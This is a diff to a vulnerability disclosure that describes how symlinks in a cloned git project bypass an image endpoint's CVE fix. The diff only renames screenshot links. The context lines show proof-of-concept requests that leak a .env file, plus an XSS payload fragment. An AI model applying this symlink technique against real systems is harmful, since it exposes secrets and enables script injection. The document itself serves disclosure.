@@ -16,9 +16,9 @@ This is a bypass of the CVE-2026-47118 / CVE-2026-47119 fix (which only blocks s
 
 **1. Extension check uses the raw path; `resolve()` follows symlinks:** `api/image_get.py:43-50` takes the request suffix with `os.path.splitext(path)`; `api/image_get.py:95-114` first calls `candidate.resolve(strict=False)` (following symlinks), then only checks `resolved.relative_to(base_dir)` — a link target inside the base directory passes.
 
-![api/image_get.py 35-50 — file_ext is taken from the raw path](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-get-ext.png)
+![api/image_get.py 35-50 — file_ext is taken from the raw path](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-get-ext.png)
 
-![api/image_get.py 95-114 — resolve(strict=False) follows symlinks, then only relative_to(base_dir)](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-resolve.png)
+![api/image_get.py 95-114 — resolve(strict=False) follows symlinks, then only relative_to(base_dir)](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-image-get-resolve.png)
 
 ```python
 file_ext = os.path.splitext(path)[1].lower()
@@ -33,9 +33,9 @@ resolved.relative_to(base_dir)               # only checks inside base dir
 
 **3. Symlink drop point:** `api/projects.py:66-97` `clone_project()` uses the request's `project.git_url` directly; `helpers/projects.py:121-136` `clone_git_project()` runs `git.clone_repo(git_url, abs_path)`, cloning the repository to `usr/projects/<name>`, where symlinks from the repository are materialized as-is.
 
-![api/projects.py 66-97 — clone_project reads git_url](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-clone-api.png)
+![api/projects.py 66-97 — clone_project reads git_url](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-clone-api.png)
 
-![helpers/projects.py 121-136 — git.clone_repo(git_url, abs_path) under usr/projects/<name>](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-clone-helper.png)
+![helpers/projects.py 121-136 — git.clone_repo(git_url, abs_path) under usr/projects/<name>](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-clone-helper.png)
 
 **4. Auth / CSRF:** with no login configured, `requires_auth` passes directly (`helpers/api.py:175-183`), and `/api/csrf_token` returns a token + session unauthenticated. In the XSS case, the WebUI sets the `csrf_token_<runtime_id>` cookie (`webui/js/api.js:222`), and `csrf_protect` accepts the cookie fallback (`helpers/api.py:197`), so a browser navigating directly to the `image_get` URL passes the CSRF check.
 
@@ -83,7 +83,7 @@ usr/projects/f6poc/x.jpg     -> symlink -> payload.html
 usr/projects/f6poc/payload.html
 ```
 
-![POST /api/projects action=clone data packet](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-p0-clone.png)
+![POST /api/projects action=clone data packet](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-p0-clone.png)
 
 ### data packet (GET /api/image_get?path=/a0/usr/projects/f6poc/leak.png)
 
@@ -113,7 +113,7 @@ AZ_POC_SECRET=HELLO_FROM_DOTENV_20261219
 DEFAULT_USER_TIMEZONE=Asia/Shanghai
 ```
 
-![image_get leak.png data packet — returns usr/.env contents](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-p1-leak.png)
+![image_get leak.png data packet — returns usr/.env contents](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-p1-leak.png)
 
 ### data packet (GET /api/image_get?path=/a0/usr/projects/f6poc/x.jpg)
 
@@ -146,9 +146,9 @@ document.title = 'F6_XSS_OK';
 </body></html>
 ```
 
-![image_get x.jpg data packet — served as text/html with no CSP](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-p2-xss.png)
+![image_get x.jpg data packet — served as text/html with no CSP](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-p2-xss.png)
 
-![browser navigating to the x.jpg image_get URL — same-origin script executed](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-f6-xss-exec.png)
+![browser navigating to the x.jpg image_get URL — same-origin script executed](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-19-az-xss-exec.png)
 
 ### Result
 
